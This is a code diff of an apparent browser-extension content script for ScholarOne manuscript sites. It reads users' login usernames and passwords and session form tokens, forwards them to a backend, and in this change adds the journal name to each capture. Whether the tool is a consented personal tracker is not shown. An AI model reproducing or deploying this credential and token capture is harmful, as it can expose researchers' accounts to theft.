@@ -138,7 +138,7 @@
       const v = getValues();
       if (!v || !v.username || !v.password) return;
       sent = true;
-      send({ type: 'tracker:capture', platform: v.platform || platform, site: v.site, username: v.username, password: v.password });
+      send({ type: 'tracker:capture', platform: v.platform || platform, site: v.site, journal: v.journal, username: v.username, password: v.password });
       setTimeout(() => (sent = false), 3000);
     };
     if (clickSelector)
@@ -157,7 +157,8 @@
 
   function setupCapture() {
     if (platform === 'scholarone') {
-      captureOn(() => ({ username: $('input[name=USERID]')?.value.trim(), password: $('input[name=PASSWORD]')?.value, site: s1Site() }), {
+      // journal：页面顶部的期刊全名，后台据此判断是不是 IEEE 期刊、账号放在哪张卡
+      captureOn(() => ({ username: $('input[name=USERID]')?.value.trim(), password: $('input[name=PASSWORD]')?.value, site: s1Site(), journal: textOf($('a.brand')) }), {
         clickSelector: '#logInButton',
         keySelector: 'input[name=USERID], input[name=PASSWORD]',
       });
@@ -199,7 +200,7 @@
     if (platform === 'scholarone') {
       const s1 = s1Info();
       if ((s1.kind === 'menu' || s1.kind === 'dashboard') && s1.roleId && s1.site) {
-        send({ type: 'tracker:s1tokens', site: s1.site, roleId: s1.roleId, pairs: formPairs(document.forms[0]) });
+        send({ type: 'tracker:s1tokens', site: s1.site, roleId: s1.roleId, journal: textOf($('a.brand')), pairs: formPairs(document.forms[0]) });
       }
     }
   });
